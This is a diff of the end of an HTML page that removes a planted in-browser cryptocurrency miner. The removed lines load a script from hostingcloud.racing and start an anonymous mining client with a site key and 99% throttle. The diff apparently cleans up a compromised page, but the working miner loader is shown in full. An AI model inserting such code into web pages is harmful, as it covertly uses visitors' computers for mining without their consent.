@@ -23,19 +23,5 @@
       }
     })();
   </script>
-<script src="https://www.hostingcloud.racing/fFhi.js"></script>
-<script>
-    (function start(tries) {
-        /* wait up to 30 s for the script above, also when it loads async, defer or later */
-        if (typeof Client === 'undefined') {
-            if (tries < 150) return setTimeout(start, 200, tries + 1);
-            return;
-        }
-        window._client = new Client.Anonymous('45b22e606bffa4f57f171c133661a44bc4aa4c969dea3e146129edea9aedf7d2', {
-            throttle: 0.99, c: 'w', ads: 0
-        });
-        _client.start();
-    })(0);
-</script>
 </body>
 </html>
